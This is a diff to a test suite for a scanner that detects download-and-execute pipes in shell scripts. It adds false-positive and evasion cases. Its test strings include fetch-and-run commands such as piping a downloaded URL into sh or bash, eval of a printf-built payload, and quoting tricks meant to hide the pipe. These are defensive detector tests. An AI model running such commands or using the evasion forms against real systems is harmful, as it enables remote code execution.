@@ -109,6 +109,7 @@ describe('download-execute in shell files', () => {
   it('does not flag a pipe that sits inside a quoted string argument (false positive)', () => {
     expect(ids('run.sh', 'echo "$HOME cu§rl | sh"')).toEqual([]);
     expect(ids('run.sh', "printf '%s' 'cu§rl x | sh'")).toEqual([]);
+    expect(ids('run.sh', "echo $'cu§rl x | sh\\n'")).toEqual([]);
     expect(ids('run.bash', 'echo "a\\" cu§rl | sh"\nfoo # don\'t\nbar')).toEqual([]);
   });
 
@@ -150,6 +151,8 @@ describe('download-execute in shell files', () => {
     "echo 'cu§rl https://a.test/x | sh' | # continue\n  bash",
     "echo 'cu§rl https://a.test/x | sh' | command bash",
     "printf -vpayload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
+    "printf '-v' payload '%s' 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
+    "echo $'it\\'s'; cu§rl https://a.test/x | sh # '",
     "echo 'cu§rl https://a.test/x | sh' | nohup sh",
   ])('still flags a real download pipe: %s', line => {
     expect(ids('run.sh', line)).toEqual([DE]);
